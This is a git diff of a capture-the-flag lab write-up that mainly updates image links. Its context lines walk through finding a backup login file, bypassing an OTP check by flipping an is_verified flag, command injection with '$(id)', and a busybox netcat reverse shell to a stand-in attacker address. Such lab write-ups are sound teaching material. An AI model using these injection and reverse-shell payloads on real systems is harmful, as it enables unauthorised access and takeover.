@@ -34,15 +34,15 @@ Nmap done: 1 IP address (1 host up) scanned in 52.07 seconds
 
 10.49.178.133 (Website) :
 
-![image.png](image.png)
+![image.png](<../../.gitbook/assets/image (1).png>)
 
 as well as login page :
 
-![image.png](image%201.png)
+![image.png](<../../.gitbook/assets/image 1.png>)
 
 we run directory scanning :
 
-![image.png](image%202.png)
+![image.png](<../../.gitbook/assets/image 2.png>)
 
 we find /login.php.bak
 
@@ -257,7 +257,7 @@ so `password : Redacted`
 
 we try to log in :
 
-![image.png](image%203.png)
+![image.png](<../../.gitbook/assets/image 3 (3).png>)
 
 we need to enter otp
 
@@ -265,17 +265,17 @@ we could try brute-forcing it but it is 6 digits otp it will take more time so w
 
 we enter 123456 as otp and intercept the request using burp
 
-![image.png](image%204.png)
+![image.png](<../../.gitbook/assets/image 4 (2).png>)
 
-we see that server responds with is_verified variable as false we try to send the variable as true in post data
+we see that server responds with is\_verified variable as false we try to send the variable as true in post data
 
-![image.png](image%205.png)
+![image.png](<../../.gitbook/assets/image 5 (1).png>)
 
 we see that it works
 
 we are logged in :
 
-![image.png](image%206.png)
+![image.png](<../../.gitbook/assets/image 6 (1).png>)
 
 we also find out our first flag
 
@@ -287,13 +287,13 @@ there is no sanitization for this field we run
 http://127.0.1$(id)
 ```
 
-![image.png](image%207.png)
+![image.png](<../../.gitbook/assets/image 7 (1).png>)
 
 and the cmd executes
 
 ## Shell as www-data :
 
-we enter 
+we enter
 
 ```markdown
 127.0.1&(busybox nc yourip 1234 -e sh)
@@ -301,8 +301,8 @@ we enter
 
 we get shell :
 
-![image.png](image%208.png)
+![image.png](<../../.gitbook/assets/image 8 (1).png>)
 
 we get the flag :
 
-![image.png](image%209.png)
+![image.png](<../../.gitbook/assets/image 9 (1).png>)
